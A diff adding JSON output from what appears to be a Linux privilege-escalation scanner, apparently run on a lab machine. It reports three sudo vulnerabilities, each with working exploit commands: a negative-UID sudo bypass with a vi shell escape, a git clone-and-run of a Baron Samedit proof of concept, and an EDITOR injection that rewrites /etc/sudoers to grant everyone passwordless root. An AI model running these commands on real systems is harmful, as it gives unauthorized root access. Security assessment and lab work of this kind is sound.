@@ -1,0 +1,124 @@
+{
+  "os": "linux",
+  "total": 3,
+  "findings": [
+    {
+      "type": "sudo_not_root_bypass",
+      "severity": "CRITICAL",
+      "binary": "vi",
+      "full_path": "/usr/bin/vi",
+      "nopasswd": true,
+      "cve": "CVE-2019-14287",
+      "commands": [
+        "# CVE-2019-14287: sudo (ALL, !root) exclusion bypass via negative UID",
+        "sudo -u#-1 /usr/bin/vi /home/gwendoline/user.txt",
+        "# Once inside vi, escape to a shell: :shell"
+      ],
+      "primary_command": [
+        "sudo -u#-1 /usr/bin/vi /home/gwendoline/user.txt"
+      ],
+      "other_commands": [
+        "# CVE-2019-14287: sudo (ALL, !root) exclusion bypass via negative UID",
+        "# Once inside vi, escape to a shell: :shell"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "sudo_cve",
+      "severity": "CRITICAL",
+      "cve": "CVE-2021-3156",
+      "name": "Baron Samedit",
+      "commands": [
+        "# CVE-2021-3156 Baron Samedit — installed sudo 1.8.16 is in the vulnerable range",
+        "sudoedit -s Y",
+        "# password prompt = vulnerable; help text = patched",
+        "# PoC: git clone https://github.com/blasty/CVE-2021-3156 && cd CVE-2021-3156 && make && ./exploit",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "primary_command": [
+        "sudoedit -s Y"
+      ],
+      "other_commands": [
+        "# CVE-2021-3156 Baron Samedit — installed sudo 1.8.16 is in the vulnerable range",
+        "# password prompt = vulnerable; help text = patched",
+        "# PoC: git clone https://github.com/blasty/CVE-2021-3156 && cd CVE-2021-3156 && make && ./exploit",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "certainty": "needs-check",
+      "verify": "sudoedit -s Y",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "sudo_cve",
+      "severity": "CRITICAL",
+      "cve": "CVE-2023-22809",
+      "name": "sudoedit EDITOR args injection",
+      "commands": [
+        "# CVE-2023-22809 sudoedit EDITOR args injection — installed sudo 1.8.16 is in the vulnerable range",
+        "sudo --version",
+        "# needs a sudoedit rule for a file you can edit, e.g.: sudoedit /etc/hosts",
+        "EDITOR='vim -- /etc/sudoers' sudoedit /etc/hosts",
+        "# in vim: :wq overwrites /etc/sudoers — add: ALL ALL=(ALL) NOPASSWD: ALL",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "primary_command": [
+        "sudo --version",
+        "EDITOR='vim -- /etc/sudoers' sudoedit /etc/hosts"
+      ],
+      "other_commands": [
+        "# CVE-2023-22809 sudoedit EDITOR args injection — installed sudo 1.8.16 is in the vulnerable range",
+        "# needs a sudoedit rule for a file you can edit, e.g.: sudoedit /etc/hosts",
+        "# in vim: :wq overwrites /etc/sudoers — add: ALL ALL=(ALL) NOPASSWD: ALL",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "certainty": "needs-check",
+      "verify": "sudo --version",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 3,
+    "modules_total": 30,
+    "modules_matched": 5,
+    "modules_without_section": [
+      "suid",
+      "capabilities",
+      "doas",
+      "cron",
+      "writable_cron",
+      "writable_passwd",
+      "shadow_readable",
+      "path_hijack",
+      "groups",
+      "nfs",
+      "systemd_service",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "credentials",
+      "wildcard_injection",
+      "motd_writable",
+      "lxd_group",
+      "docker_group",
+      "tmux_socket",
+      "service_binary",
+      "ssh_keys",
+      "screen_exploit",
+      "writable_cron_d",
+      "writable_exec_script"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
